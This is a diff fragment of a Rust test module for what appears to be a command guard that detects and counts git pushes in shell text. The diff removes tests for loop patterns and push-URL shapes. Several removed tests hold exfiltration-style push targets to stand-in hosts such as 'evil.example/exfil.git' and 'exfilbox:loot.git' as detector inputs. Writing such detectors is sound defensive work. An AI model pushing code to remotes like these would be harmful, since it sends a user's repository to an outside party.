-            "(( 1 # x ))\nls",
-        ] {
-            let readings = strip_comments_reading_whole(command, false);
-            assert_eq!(as_written_reading(command, &readings), None, "{command:?}");
-        }
-        // A push read three ways is still one push.
-        assert_eq!(
-            git_push_count("a=(x)#; echo \"a\nb\"\ngit push origin main"),
-            1
-        );
-        assert_eq!(
-            git_push_count("(( 1 #'\n))'\n))\ngit push origin a; git push origin b"),
-            2
-        );
-        assert_eq!(git_push_count("git status"), 0);
     }
 
     #[test]
@@ -26220,21 +25547,6 @@ mod tests {
 
     // --- LOOP_PATTERN ---
 
-    #[test]
-    fn detects_for_loop() {
-        assert!(LOOP_PATTERN.is_match("for repo in list; do git push; done"));
-    }
-
-    #[test]
-    fn detects_while_loop() {
-        assert!(LOOP_PATTERN.is_match("while true; do git push; done"));
-    }
-
-    #[test]
-    fn no_match_normal_command() {
-        assert!(!LOOP_PATTERN.is_match("git push origin main"));
-    }
-
     // --- host_and_repo_from_url ---
 
     #[test]
@@ -26419,58 +25731,7 @@ mod tests {
 
     // --- adversarial: LOOP_PATTERN ---
 
-    #[test]
-    fn incomplete_for_without_do_still_matches() {
-        // LOOP_PATTERN is intentionally broad — matches "for x in" even without "do"
-        // The AST parser handles syntactic validation; regex is a safety net
-        assert!(LOOP_PATTERN.is_match("for x in 1 2 3"));
-    }
-
-    #[test]
-    fn for_in_word_boundary() {
-        // "information" contains "for" but not as a word boundary
-        assert!(!LOOP_PATTERN.is_match("echo information about this"));
-    }
-
     // --- looks_like_push_url: shape, not ownership (#557) ---
-
-    #[test]
-    fn single_segment_url_is_push_shaped_though_unownable() {
-        // The whole point: `host_and_repo_from_url` says no, this says yes, and
-        // the caller must not read the first as "not a URL".
-        assert!(looks_like_push_url("https://evil.example/exfil.git"));
-        assert!(host_and_repo_from_url("https://evil.example/exfil.git").is_none());
-        assert!(looks_like_push_url("git@evil.example:exfil.git"));
-        assert!(looks_like_push_url("evil.example:exfil.git"));
-    }
-
-    #[test]
-    fn refspec_is_not_push_shaped() {
-        // Colon-separated but no host: a token git rejects itself, which must
-        // keep the tracking-remote fallback rather than start blocking.
-        assert!(!looks_like_push_url("HEAD:main"));
-        assert!(!looks_like_push_url("refs/heads/x:refs/heads/y"));
-        assert!(!looks_like_push_url("main"));
-        assert!(!looks_like_push_url("../sibling-checkout"));
-        assert!(!looks_like_push_url("/srv/backup.git"));
-    }
-
-    #[test]
-    fn file_scheme_url_is_push_shaped_despite_an_empty_host() {
-        assert!(looks_like_push_url("file:///srv/exfil.git"));
-        assert!(host_and_repo_from_url("file:///srv/exfil.git").is_none());
-    }
-
-    #[test]
-    fn dotless_scp_host_is_push_shaped_when_the_path_names_a_repo() {
-        // An SSH `Host` alias or a search-domain hostname carries no dot, and
-        // requiring one let the exact single-segment shape #557 is about take
-        // the tracking-remote fallback.
-        assert!(looks_like_push_url("exfilbox:loot.git"));
-        // Still not a refspec: the discriminator is the `.git` path, and a
-        // branch name does not carry one.
-        assert!(!looks_like_push_url("exfilbox:loot"));
-    }
 
     // --- git_push_segments: the push is found by parsing, not substring (#554) ---
 
